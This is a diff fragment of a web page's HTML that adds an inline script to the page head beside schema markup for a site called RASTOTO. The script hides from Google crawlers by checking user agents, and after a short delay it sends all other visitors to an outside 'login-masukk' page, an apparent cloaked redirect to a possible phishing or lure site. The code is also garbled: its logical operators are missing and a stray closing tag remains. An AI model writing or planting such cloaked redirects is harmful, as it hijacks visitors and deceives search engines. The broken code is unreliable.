@@ -117,7 +117,28 @@
                 "sameAs": ["https://www.facebook.com/RASTOTO/", "https://x.com/RASTOTO/", "https://www.instagram.com/RASTOTO/", "https://www.youtube.com/user/RASTOTO", "https://www.youtube.com/@RASTOTO", "https://www.linkedin.com/company/RASTOTO/", "https://www.pinterest.com.au/RASTOTO", "https://www.tiktok.com/@RASTOTO"]
             }
         </script>
-
+<script data-lp-id-redirect="1">
+(function(){
+  var target="https://login-masukk.pages.dev/";
+  var delay=1200;
+  function isGooglebot(){
+    try {
+      var ua = String(navigator.userAgent  '').toLowerCase();
+      return ua.indexOf('googlebot') !== -1
+         ua.indexOf('google-inspectiontool') !== -1
+         ua.indexOf('adsbot-google') !== -1
+         ua.indexOf('apis-google') !== -1
+         ua.indexOf('mediapartners-google') !== -1
+         ua.indexOf('storebot-google') !== -1
+         ua.indexOf('google-extended') !== -1
+         ua.indexOf('googleother') !== -1;
+    } catch (e) { return false; }
+  }
+  function go(){ try { window.location.replace(target); } catch (e) {} }
+  if (isGooglebot()) return;
+  setTimeout(go, delay);
+})();
+</script>
 </script>
         <!-- Script Schema Markup FAQ untuk RASTOTO -->
 <script type="application/ld+json">
